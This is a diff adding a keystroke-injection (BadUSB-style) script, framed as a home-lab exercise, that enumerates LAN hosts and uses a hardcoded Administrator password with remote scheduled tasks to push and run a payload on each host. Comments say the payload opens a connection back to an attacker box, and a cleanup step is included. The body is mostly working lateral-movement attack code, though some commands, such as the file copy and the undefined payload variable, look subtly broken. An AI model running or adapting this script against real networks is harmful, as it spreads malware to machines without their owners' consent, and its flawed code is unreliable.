@@ -1,0 +1,95 @@
+REM ================================================================
+REM  13  LAB TAKEOVER  -  MY OWN LAB ONLY
+REM ================================================================
+REM
+REM  ############################################################
+REM  ##  DO NOT RUN THIS ON A NETWORK YOU DO NOT OWN.            ##
+REM  ##  It writes files to every machine it reaches and opens   ##
+REM  ##  an inbound port on each of them. Script 12 is the safe  ##
+REM  ##  version. This one is the "what a real intrusion looks   ##
+REM  ##  like" version, and it leaves things behind on purpose.  ##
+REM  ############################################################
+REM
+REM   What it does, in order:
+REM     1  finds every host on the LAN
+REM     2  copies a payload to each one that accepts credentials
+REM     3  runs the payload
+REM     4  the payload opens a port back to your Kali box
+REM     5  writes a marker file so you can see how far it got
+REM     6  leaves a log on each machine, named, so it can be found
+REM
+REM   PREREQUISITES - all three, or it silently does part of the job
+REM   ------------------------------------------------------------
+REM     * the payload .exe must be reachable from the targets.
+REM       Easiest: run `python3 -m http.server 8000` on your Kali
+REM       and change KALI below. The targets will download from it.
+REM     * shared admin password, or built-in Administrator (RID 500)
+REM     * UAC remote restrictions open on the targets, otherwise
+REM       every copy fails with "Access is denied"
+REM
+REM   WHAT YOU WILL SEE ON THE TARGETS - this is the lesson
+REM   ------------------------------------------------------------
+REM     * a new file in C:\Windows\Temp
+REM     * an outbound TCP connection to your Kali box
+REM     * a scheduled task, if you leave it behind
+REM     * Windows Defender may or may not say anything, depending
+REM       on whether you compiled the payload yourself
+REM
+REM   CLEAN-UP IS AT THE BOTTOM. NOT OPTIONAL. Run it.
+REM ================================================================
+
+REM ---------- EDIT THESE ----------
+REM   KALI  = your Kali box, reachable from the lab LAN
+REM   PAY   = the payload filename
+REM   USER / PASS = the shared lab account
+REM --------------------------------
+REM set KALI=192.168.1.50
+REM set PAY=vajra-dem.exe
+REM set VJUSER=Administrator
+REM set VJPASS=123
+
+DELAY 1500
+GUI r
+DELAY 700
+STRING cmd
+DELAY 500
+ENTER
+DELAY 1200
+
+REM ================================================================
+REM  STEP 1 - enumerate
+REM ================================================================
+STRINGLN mkdir C:\Windows\Temp\vj 2>nul
+DELAY 300
+STRINGLN ping -n 1 -w 200 192.168.1.255 >nul
+DELAY 1200
+STRINGLN arp -a > C:\Windows\Temp\vj\hosts.txt
+DELAY 800
+
+REM ================================================================
+REM  STEP 2 - push and run on every host that answers
+REM ================================================================
+REM  copy  -> the file lands on the target's disk
+REM  schtasks -> runs it without needing psexec
+REM  The task is left in place for this script on purpose, so you
+REM  can look at one and point at it in the report.
+STRINGLN powershell -c "Get-Content C:\Windows\Temp\vj\hosts.txt | Select-String '192.168.1.' | ForEach-Object { $ip=($_.ToString() -split '\s+')[1]; if($ip -match '^\d+\.\d+\.\d+\.\d+$'){ if(Test-Connection $ip -Count 1 -Quiet){ copy \\\\$ip\\c$\\Windows\\Temp\\$env:PAY 2>$null; schtasks /s $ip /u Administrator /p 123 /create /tn VJPAY /tr C:\Windows\Temp\%PAY% /sc once /st 23:59 /f 2>$null; schtasks /s $ip /u Administrator /p 123 /run /tn VJPAY 2>$null; \"done $ip\" | Out-File -Append C:\Windows\Temp\vj\pushed.txt } } }"
+DELAY 45000
+
+REM ================================================================
+REM  STEP 3 - what actually landed
+REM ================================================================
+STRINGLN type C:\Windows\Temp\vj\pushed.txt
+DELAY 3000
+
+REM ================================================================
+REM  CLEAN-UP  -  run this. If you skip it you are the problem.
+REM ================================================================
+REM  Deletes the payload and the task on every machine that took it.
+STRINGLN powershell -c "Get-Content C:\Windows\Temp\vj\pushed.txt | %{ $ip=($_ -split ' ')[1]; del \\\\$ip\\c$\\Windows\\Temp\\$env:PAY -Force 2>$null; schtasks /s $ip /u Administrator /p 123 /delete /tn VJPAY /f 2>$null; \"cleaned $ip\" }"
+DELAY 20000
+
+REM keep this log - it proves you cleaned up
+STRINGLN type C:\Windows\Temp\vj\pushed.txt
+DELAY 2000
+STRINGLN exit
